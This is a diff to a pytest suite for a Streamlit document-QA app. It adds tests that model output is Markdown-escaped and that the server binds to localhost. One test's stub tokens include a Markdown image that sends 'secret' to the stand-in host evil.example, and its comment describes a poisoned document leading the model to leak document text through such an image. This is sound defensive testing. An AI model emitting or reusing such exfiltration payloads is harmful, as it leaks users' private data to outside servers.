@@ -1,5 +1,6 @@
 """Tests for the Streamlit app, driven headlessly with ``streamlit.testing``."""
 
+import re
 from pathlib import Path
 
 import pytest
@@ -100,7 +101,8 @@ def texts(elements) -> str:
 @pytest.mark.db
 def test_answer_streams_and_sources_expand(geo, stubs):
     at = ask(run_app(), VOLCANO_Q)
-    assert "Basalt lava erupts [1]." in texts(at.markdown)
+    # The answer is Markdown-escaped: "[1]." is sent as "\\[1\\]\\." and renders as "[1].".
+    assert "Basalt lava erupts \\[1\\]\\." in texts(at.markdown)
     labels = [e.label for e in at.expander]
     assert "[1] geo.pdf p.1" in labels
     assert VOLCANO in texts(at.expander[labels.index("[1] geo.pdf p.1")].text)
@@ -176,3 +178,30 @@ def test_llm_down_shows_cli_message(geo, stubs, monkeypatch):
     )
     at = ask(run_app(), VOLCANO_Q)
     assert "ollama pull qwen3:8b" in texts(at.error)
+
+
+@pytest.mark.db
+def test_answer_markdown_is_escaped_so_links_and_images_never_render(geo, monkeypatch):
+    # A poisoned document could make the model emit an image whose URL carries
+    # document text to another server; the browser would fetch it on render.
+    tokens = ["Basalt lava erupts [1]. ", "![x](http://evil.example/leak?d=secret) ",
+              "[click](http://evil.example) <img src=x> `code` *bold*"]
+    generator = StubGenerator(tokens)
+    monkeypatch.setattr(factory, "make_embedder", lambda settings: StubEmbedder())
+    monkeypatch.setattr(factory, "make_generator", lambda settings: generator)
+    monkeypatch.setattr(factory, "make_scanner", lambda settings: None)
+    at = ask(run_app(), VOLCANO_Q)
+    body = texts(at.markdown)
+    assert "evil\\.example" in body  # still shown, as plain text
+    unescaped_only = re.sub(r"\\.", "", body)  # drop every backslash-escaped char
+    for special in "![]()<>`*":
+        assert special not in unescaped_only, special
+    assert "\\!\\[x\\]\\(http" in body
+
+
+def test_streamlit_server_binds_to_localhost_only():
+    import tomllib
+
+    config = tomllib.loads((APP.parents[1] / ".streamlit" / "config.toml").read_text(encoding="utf-8"))
+    assert config["server"]["address"] == "127.0.0.1"
+    assert config["server"].get("enableXsrfProtection", True) is True
